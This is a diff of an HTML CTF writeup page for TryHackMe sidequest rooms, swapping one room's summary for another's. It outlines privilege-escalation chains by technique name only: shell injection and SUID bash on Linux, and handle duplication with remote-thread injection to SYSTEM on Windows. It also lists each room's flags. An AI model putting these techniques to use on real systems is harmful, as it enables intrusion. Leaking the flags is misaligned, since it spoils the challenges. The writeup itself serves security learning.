-              <td><code>/api/recover</code> &middot; <code>household</code> param</td>
-              <td><span class="tag-cell ok">RCE as relay</span></td>
+              <td><strong>2 &middot; Trigger</strong></td>
+              <td>Debug flag is a writable file</td>
+              <td><code>logs\TDHADEBUG.log</code></td>
+              <td><span class="tag-cell warn">Debug mode on</span></td>
             </tr>
             <tr>
-              <td><strong>3 &middot; Notes</strong></td>
-              <td>Secrets left in enum output</td>
-              <td><code>flag_enum.txt</code></td>
-              <td><span class="tag-cell ok">Flag recovered</span></td>
+              <td><strong>3 &middot; Delegation</strong></td>
+              <td>Service hands its process handle to the tray</td>
+              <td><code>ExtStartSession</code> &rarr; <code>TimberlineHealthTray.exe</code></td>
+              <td><span class="tag-cell warn">SYSTEM handle in testuser process</span></td>
             </tr>
             <tr>
-              <td><strong>4 &middot; Creds</strong></td>
-              <td>Deterministic password derivation</td>
-              <td><code>keygen.py</code> &middot; hostname + fixed salt</td>
-              <td><span class="tag-cell warn">Operator password known</span></td>
+              <td><strong>4 &middot; Escalation</strong></td>
+              <td><code>DuplicateHandle</code> bypasses <code>OpenProcess</code> limits</td>
+              <td><code>PROCESS_ALL_ACCESS</code> duplicate</td>
+              <td><span class="tag-cell ok">Full control of SYSTEM svchost</span></td>
             </tr>
             <tr>
-              <td><strong>5 &middot; Root</strong></td>
-              <td>Root runner trusts operator-owned files</td>
-              <td><code>relay-maintenance-runner.py</code></td>
-              <td><span class="tag-cell ok">SUID bash &rarr; root</span></td>
+              <td><strong>5 &middot; SYSTEM</strong></td>
+              <td>Remote thread execution</td>
+              <td><code>VirtualAllocEx</code> + <code>CreateRemoteThread(WinExec)</code></td>
+              <td><span class="tag-cell ok">nt authority\system &rarr; root flag</span></td>
             </tr>
           </tbody>
         </table>
@@ -620,28 +649,28 @@ THM{the_yeti_trusted_too_soon}</pre>
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Flags</p>
-          <p class="hud faint rhs">Verified · All 5 Flags Captured</p>
+          <p class="hud faint rhs">Verified &middot; Both Flags Captured</p>
         </div>
       </div>
 
       <div class="split-cta">
         <div class="split-panel">
-          <p class="hud app-hl">Room Complete &middot; relay &rarr; operator &rarr; root</p>
-          <h3>The game was never winnable — <span class="app-hl">the box was.</span></h3>
+          <p class="hud app-hl">Room Complete &middot; testuser &rarr; tray &rarr; SYSTEM</p>
+          <h3>Nobody could get in — <span class="app-hl">the service let you in.</span></h3>
           <p>
-            Five chained flaws take you from a game you can't honestly win to a root shell: a client-exposed signing key, a textbook shell injection, secrets left behind in a previous session's trail, a password that never changes between re-images, and a "privileged helper" that trusts anything an unprivileged account hands it.
+            Two flaws carry the whole box: a crashing parser that leaves its secrets in a readable dump, and a privileged service that hands its own SYSTEM process handle to a low-privilege tray. Duplicate the handle, inject a thread, and the Administrator's desktop is one command away.
           </p>
           <ul class="check-row hud">
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>HMAC Forged</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>RCE as relay</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Operator Pivot</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Root via SUID</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Dump Mined</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Debug Flipped</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Handle Duplicated</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>SYSTEM Achieved</li>
           </ul>
         </div>
         <div class="flag-box">
           <p class="hud">Final Flag &middot; Root</p>
-          <code class="flag-val">THM{the_yeti_trusted_too_soon}</code>
-          <button class="btn copy-flag" type="button" data-flag-index="4">
+          <code class="flag-val">THM{4_d00r_k3pt_0p3n_f0r_y}</code>
+          <button class="btn copy-flag" type="button" data-flag-index="1">
             <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
             <span>Copy Flag</span>
           </button>
@@ -652,51 +681,21 @@ THM{the_yeti_trusted_too_soon}</pre>
         <div class="acard">
           <div>
             <p class="hud faint">Flag 1</p>
-            <p class="acard-q">Claim the prize the game always promised.</p>
+            <p class="acard-q">Something the service forgot to clean up.</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">THM{never_trust_a_client_side_scoreboard}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{never_trust_a_client_side_scoreboard}">Copy</button>
+            <span class="acard-val">THM{cr4sh_dump5_n3v3r_f0rg3t}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{cr4sh_dump5_n3v3r_f0rg3t}">Copy</button>
           </div>
         </div>
         <div class="acard">
           <div>
             <p class="hud faint">Flag 2</p>
-            <p class="acard-q">Your first foothold on the machine.</p>
+            <p class="acard-q">The Administrator's desktop.</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">THM{the_stream_gives_up_its_files}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{the_stream_gives_up_its_files}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 3</p>
-            <p class="acard-q">The relay left notes to itself.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{the_key_was_hiding_in_the_comments}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{the_key_was_hiding_in_the_comments}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 4</p>
-            <p class="acard-q">The same recipe, every time.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{same_recipe_every_time}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{same_recipe_every_time}">Copy</button>
-          </div>
-        </div>
-        <div class="acard">
-          <div>
-            <p class="hud faint">Flag 5</p>
-            <p class="acard-q">Who really runs the relay.</p>
-          </div>
-          <div class="acard-a">
-            <span class="acard-val">THM{the_yeti_trusted_too_soon}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{the_yeti_trusted_too_soon}">Copy</button>
+            <span class="acard-val">THM{4_d00r_k3pt_0p3n_f0r_y}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{4_d00r_k3pt_0p3n_f0r_y}">Copy</button>
           </div>
         </div>
       </div>
@@ -707,21 +706,18 @@ THM{the_yeti_trusted_too_soon}</pre>
 <footer>
   <div class="frame">
     <div class="fbottom">
-      <p class="hud faint">TryHackMe Sidequests 2026 — SQ1: The Unwinnable Game Writeup</p>
-      <p class="hud faint"><a href="aocsidequest2026.html">&larr; Sidequests 2026 Hub</a> · <a href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">tryhackme.com/room/sq1-the-unwinnable-game-se4d &#8599;</a></p>
+      <p class="hud faint">TryHackMe Sidequests 2026 — SQ4: Hand-Me-Down Writeup</p>
+      <p class="hud faint"><a href="../aocsidequest2026.html">&larr; Sidequests 2026 Hub</a> · <a href="../tryhackme.html">THM Walkthroughs</a></p>
     </div>
   </div>
 </footer>
 
 <script>
 var FLAGS = [
-  'THM{never_trust_a_client_side_scoreboard}',
-  'THM{the_stream_gives_up_its_files}',
-  'THM{the_key_was_hiding_in_the_comments}',
-  'THM{same_recipe_every_time}',
-  'THM{the_yeti_trusted_too_soon}'
+  'THM{cr4sh_dump5_n3v3r_f0rg3t}',
+  'THM{4_d00r_k3pt_0p3n_f0r_y}'
 ];
-var ROOM_URL = 'https://tryhackme.com/room/sq1-the-unwinnable-game-se4d';
+var ROOM_URL = 'https://tryhackme.com/room/sq4-hand-me-down-t18';
 
 function $(s, c){ return (c||document).querySelector(s); }
 function $$(s, c){ return Array.prototype.slice.call((c||document).querySelectorAll(s)); }
